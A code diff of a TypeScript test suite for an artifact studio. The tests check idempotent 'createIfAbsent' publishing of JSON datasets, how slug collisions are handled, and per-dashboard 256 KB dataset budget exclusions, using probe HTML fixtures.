-    const publishedCalls: Array<{ slug: string; kind: string }> = [];
+    const publishedCalls: Array<{
+      slug: string;
+      kind: string;
+      createIfAbsent?: boolean;
+      mutated: boolean;
+    }> = [];
 
-    mockArtifactRead.mockImplementation(async (input) => {
-      if (input.artifactIdOrSlug === "ml-experiments-data") {
-        if (seededDatasetOnServer !== null) {
-          return { _tag: "Success", value: seededDatasetOnServer };
-        }
-        return makeNotFoundFailure(input.artifactIdOrSlug);
-      }
-      return {
-        _tag: "Success",
-        value: makeLoadedContent(
-          makeArtifactMeta({
-            id: "art-ml-experiment-tracker",
-            slug: "ml-experiment-tracker",
-            title: "ML Experiment & Ablation Tracker",
-            kind: "html",
-          }),
-          "<!doctype html><html><head></head><body>ok</body></html>",
-          1,
-        ),
-      };
-    });
+    mockArtifactRead.mockImplementation(async () => ({
+      _tag: "Success",
+      value: makeLoadedContent(
+        makeArtifactMeta({
+          id: "art-ml-experiment-tracker",
+          slug: "ml-experiment-tracker",
+          title: "ML Experiment & Ablation Tracker",
+          kind: "html",
+        }),
+        "<!doctype html><html><head></head><body>ok</body></html>",
+        1,
+      ),
+    }));
 
     mockArtifactPublish.mockImplementation(async (input) => {
-      publishedCalls.push({ slug: input.slug, kind: input.kind });
       if (input.kind === "json") {
+        if (input.createIfAbsent && seededDatasetOnServer !== null) {
+          publishedCalls.push({
+            slug: input.slug,
+            kind: input.kind,
+            createIfAbsent: true,
+            mutated: false,
+          });
+          return { _tag: "Success", value: seededDatasetOnServer };
+        }
+        publishedCalls.push({
+          slug: input.slug,
+          kind: input.kind,
+          ...(input.createIfAbsent !== undefined ? { createIfAbsent: input.createIfAbsent } : {}),
+          mutated: true,
+        });
         const meta = makeArtifactMeta({
           id: `art-${input.slug}`,
           slug: input.slug,
@@ -1300,6 +1406,7 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
         seededDatasetOnServer = content;
         return { _tag: "Success", value: content };
       }
+      publishedCalls.push({ slug: input.slug, kind: input.kind, mutated: true });
       htmlPublishAttempt += 1;
       if (htmlPublishAttempt === 1) {
         return {
@@ -1317,7 +1424,7 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
       return { _tag: "Success", value: makeLoadedContent(meta, input.content, 1) };
     });
 
-    // 1. Partial-success retry with stale existingArtifacts={[]} must NOT republish/overwrite JSON on retry.
+    // 1. Partial-success retry with stale existingArtifacts={[]} calls createIfAbsent: true and preserves v1 JSON untouched.
     await using retryScreen = await render(
       <ProjectHubArtifactsTab
         environmentId={ENV_ID}
@@ -1335,8 +1442,8 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
 
     await vi.waitFor(() => {
       expect(publishedCalls).toEqual([
-        { slug: "ml-experiments-data", kind: "json" },
-        { slug: "ml-experiment-tracker", kind: "html" },
+        { slug: "ml-experiments-data", kind: "json", createIfAbsent: true, mutated: true },
+        { slug: "ml-experiment-tracker", kind: "html", mutated: true },
       ]);
     });
 
@@ -1344,15 +1451,23 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
     await userEvent.click(useButtons.first());
     await vi.waitFor(() => {
       expect(publishedCalls).toEqual([
-        { slug: "ml-experiments-data", kind: "json" },
-        { slug: "ml-experiment-tracker", kind: "html" },
-        { slug: "ml-experiment-tracker", kind: "html" },
+        { slug: "ml-experiments-data", kind: "json", createIfAbsent: true, mutated: true },
+        { slug: "ml-experiment-tracker", kind: "html", mutated: true },
+        { slug: "ml-experiments-data", kind: "json", createIfAbsent: true, mutated: false },
+        { slug: "ml-experiment-tracker", kind: "html", mutated: true },
       ]);
     });
-    expect(publishedCalls.filter((call) => call.slug === "ml-experiments-data")).toHaveLength(1);
+    expect(
+      publishedCalls.filter((call) => call.slug === "ml-experiments-data" && call.mutated),
+    ).toHaveLength(1);
+    expect(
+      mockArtifactRead.mock.calls.some(
+        (call) => call[0].artifactIdOrSlug === "ml-experiments-data",
+      ),
+    ).toBe(false);
     await retryScreen.unmount();
 
-    // 2. Non-JSON slug collision must NOT be treated as existing JSON and must NOT clobber the markdown artifact.
+    // 2. Non-JSON slug collision race: createIfAbsent returns existing markdown artifact untouched -> picker blocks HTML publish.
     resetTestState();
     const markdownCollision = makeArtifactMeta({
       id: "art-md-collision",
@@ -1361,14 +1476,18 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
       kind: "markdown",
       mimeType: "text/markdown",
     });
-    mockArtifactRead.mockImplementation(async (input) => {
-      if (input.artifactIdOrSlug === "ml-experiments-data") {
+    mockArtifactRead.mockImplementation(async () => ({
+      _tag: "Success",
+      value: makeLoadedContent(markdownCollision, "# User markdown notes", 1),
+    }));
+    mockArtifactPublish.mockImplementation(async (input) => {
+      if (input.slug === "ml-experiments-data" && input.createIfAbsent) {
         return {
           _tag: "Success",
           value: makeLoadedContent(markdownCollision, "# User markdown notes", 1),
         };
       }
-      return makeNotFoundFailure(input.artifactIdOrSlug);
+      return makeNotFoundFailure(input.slug);
     });
 
     await using collisionScreen = await render(
@@ -1387,15 +1506,202 @@ describe("ArtifactStudioFrame & ProjectHubArtifactsTab", () => {
     await userEvent.click(collisionUseButtons.first());
 
     await vi.waitFor(() => {
-      expect(mockArtifactRead).toHaveBeenCalledWith(
-        {
+      expect(mockArtifactPublish).toHaveBeenCalledWith(
+        expect.objectContaining({
           projectId: PROJECT_ID,
-          artifactIdOrSlug: "ml-experiments-data",
-        },
-        expect.anything(),
+          slug: "ml-experiments-data",
+          kind: "json",
+          createIfAbsent: true,
+        }),
       );
     });
-    expect(mockArtifactPublish).not.toHaveBeenCalled();
+    expect(
+      mockArtifactPublish.mock.calls.some((call) => call[0].slug === "ml-experiment-tracker"),
+    ).toBe(false);
     expect(collisionScreen.container.textContent).not.toContain("ml-experiment-tracker");
+  });
+
+  it("keeps 256 KB cumulative batch-budget exclusions scoped to the active dashboard so switching dashboards loads shared datasets cleanly", async () => {
+    resetTestState();
+    const pad = "x".repeat(100 * 1024);
+    const ds1Content = JSON.stringify({ label: "ds1", pad });
+    const ds2Content = JSON.stringify({ label: "ds2", pad });
+    const ds3Content = JSON.stringify({ label: "ds3", pad });
+    const ds1Meta = makeArtifactMeta({
+      id: "art-ds1",
+      slug: "budget-ds-1",
+      title: "Budget DS 1",
+      kind: "json",
+      mimeType: "application/json",
+    });
+    const ds2Meta = makeArtifactMeta({
+      id: "art-ds2",
+      slug: "budget-ds-2",
+      title: "Budget DS 2",
+      kind: "json",
+      mimeType: "application/json",
+    });
+    const ds3Meta = makeArtifactMeta({
+      id: "art-ds3",
+      slug: "budget-ds-3",
+      title: "Budget DS 3",
+      kind: "json",
+      mimeType: "application/json",
+    });
+    const dashAMeta = makeArtifactMeta({
+      id: "art-dash-a",
+      slug: "dash-a",
+      title: "Dashboard A",
+      kind: "html",
+    });
+    const dashBMeta = makeArtifactMeta({
+      id: "art-dash-b",
+      slug: "dash-b",
+      title: "Dashboard B",
+      kind: "html",
+    });
+
+    const makeProbeDash = (id: string, sources: string) => `<!doctype html>
+<html>
+<head><meta name="t3-studio-sources" content="${sources}"></head>
+<body>
+  <script>
+    (function () {
+      function report(data) {
+        if (!data) return;
+        window.parent.parent.postMessage({
+          type: "test:budget-probe",
+          dash: ${JSON.stringify(id)},
+          ds1: data.datasets["budget-ds-1"] ? data.datasets["budget-ds-1"].label : null,
+          ds2: data.datasets["budget-ds-2"] ? data.datasets["budget-ds-2"].label : null,
+          ds3: data.datasets["budget-ds-3"] ? data.datasets["budget-ds-3"].label : null,
+          ds3Truncated: Boolean((data.sources.bound.find(function (b) { return b.slug === "budget-ds-3"; }) || {}).truncated)
+        }, "*");
+      }
+      if (window.__T3_ARTIFACT_STUDIO__) {
+        window.__T3_ARTIFACT_STUDIO__.onData(report);
+      }
+      report(window.__T3_ARTIFACT_DATA__);
+    })();
+  </script>
+</body>
+</html>`;
+
+    const blobsById = new Map<string, { meta: ProjectArtifactMeta; content: string }>([
+      [ds1Meta.id, { meta: ds1Meta, content: ds1Content }],
+      [ds2Meta.id, { meta: ds2Meta, content: ds2Content }],
+      [ds3Meta.id, { meta: ds3Meta, content: ds3Content }],
+    ]);
+
+    mockArtifactRead.mockImplementation(async (input) => {
+      const entry = blobsById.get(input.artifactIdOrSlug);
+      if (!entry) return makeNotFoundFailure(input.artifactIdOrSlug);
+      const byteSize = new TextEncoder().encode(entry.content).byteLength;
+      if (input.maxBytes !== undefined && byteSize > input.maxBytes) {
+        return makeMaxBytesFailure(entry.meta.slug, 1, byteSize, input.maxBytes);
+      }
+      return {
+        _tag: "Success",
+        value: makeLoadedContent(entry.meta, entry.content, 1),
+      };
+    });
+
+    const probes: Array<{
+      dash: string;
+      ds1: string | null;
+      ds2: string | null;
+      ds3: string | null;
+      ds3Truncated: boolean;
+    }> = [];
+    const onMessage = (event: MessageEvent) => {
+      if (event.data?.type === "test:budget-probe") {
+        probes.push(event.data);
+      }
+    };
+    window.addEventListener("message", onMessage);
+
+    try {
+      const snapshot = makeSnapshot({
+        revision: 1,
+        artifacts: [dashAMeta, dashBMeta, ds1Meta, ds2Meta, ds3Meta],
+      });
+      const loadedDashA = makeLoadedContent(
+        dashAMeta,
+        makeProbeDash("A", "budget-ds-1, budget-ds-2, budget-ds-3"),
+        1,
+      );
+      const loadedDashB = makeLoadedContent(dashBMeta, makeProbeDash("B", "budget-ds-3"), 1);
+
+      // 1. Dashboard A binds [ds1, ds2, ds3] (300 KB total): ds1 + ds2 load, ds3 is excluded for Dashboard A's 256 KB batch budget.
+      await using screen = await render(
+        <ArtifactStudioFrame
+          environmentId={ENV_ID}
+          projectId={PROJECT_ID}
+          snapshot={snapshot}
+          loaded={loadedDashA}
+        />,
+      );
+
+      await vi.waitFor(() => {
+        expect(
+          probes.some(
+            (p) =>
+              p.dash === "A" &&
+              p.ds1 === "ds1" &&
+              p.ds2 === "ds2" &&
+              p.ds3 === null &&
+              p.ds3Truncated,
+          ),
+        ).toBe(true);
+      });
+      await expect.element(page.getByText("1 dataset warning")).toBeVisible();
+
+      // 2. Switch to Dashboard B binding ONLY [ds3] (100 KB <= 256 KB): must load ds3 cleanly without manual refresh!
+      await screen.rerender(
+        <ArtifactStudioFrame
+          environmentId={ENV_ID}
+          projectId={PROJECT_ID}
+          snapshot={snapshot}
+          loaded={loadedDashB}
+        />,
+      );
+
+      await vi.waitFor(() => {
+        expect(
+          probes.some((p) => p.dash === "B" && p.ds3 === "ds3" && p.ds3Truncated === false),
+        ).toBe(true);
+      });
+      expect(screen.container.textContent).not.toContain("dataset warning");
+
+      // 3. Switch back to Dashboard A: all 3 are now in intrinsic cache; Dashboard A dynamically excludes ds3 with zero extra RPCs!
+      const readsBeforeReturnToA = mockArtifactRead.mock.calls.length;
+      const probesBeforeReturnToA = probes.length;
+      await screen.rerender(
+        <ArtifactStudioFrame
+          environmentId={ENV_ID}
+          projectId={PROJECT_ID}
+          snapshot={snapshot}
+          loaded={loadedDashA}
+        />,
+      );
+
+      await vi.waitFor(() => {
+        expect(
+          probes
+            .slice(probesBeforeReturnToA)
+            .some(
+              (p) =>
+                p.dash === "A" &&
+                p.ds1 === "ds1" &&
+                p.ds2 === "ds2" &&
+                p.ds3 === null &&
+                p.ds3Truncated,
+            ),
+        ).toBe(true);
+      });
+      expect(mockArtifactRead).toHaveBeenCalledTimes(readsBeforeReturnToA);
+    } finally {
+      window.removeEventListener("message", onMessage);
+    }
   });
 });
